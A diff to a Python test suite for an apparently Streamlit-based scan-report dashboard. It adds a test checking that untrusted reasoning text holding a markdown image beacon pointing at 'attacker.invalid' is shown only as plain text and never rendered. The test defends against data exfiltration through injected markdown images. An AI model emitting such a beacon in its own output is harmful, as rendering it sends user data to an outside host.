@@ -147,6 +147,18 @@ def test_headless_smoke_every_page(monkeypatch: pytest.MonkeyPatch, reports: Pat
     assert any("SECRET-RULES" in t.value for t in at.text)
 
 
+def test_detail_renders_untrusted_reasoning_as_plain_text(monkeypatch: pytest.MonkeyPatch, tmp_path: Path) -> None:
+    beacon = "![x](https://attacker.invalid/?d=leak)"
+    _write(tmp_path / "r" / "one.json", [_row("evil", True, reasoning=f"reply had {beacon}", name=f"n {beacon}")],
+           "D", 90.0, time.time())
+    at = _app(monkeypatch, tmp_path / "r", tmp_path)
+    at.sidebar.radio(key="page").set_value("Scan detail").run()
+    assert not at.exception
+    assert any(beacon in t.value for t in at.text)
+    rendered = [m.value for m in at.markdown] + [c.value for c in at.caption]
+    assert not any("attacker.invalid" in str(v) for v in rendered)
+
+
 def test_headless_override_form(monkeypatch: pytest.MonkeyPatch, reports: Path, tmp_path: Path) -> None:
     at = _app(monkeypatch, reports, tmp_path)
     at.sidebar.radio(key="page").set_value("Overrides").run()
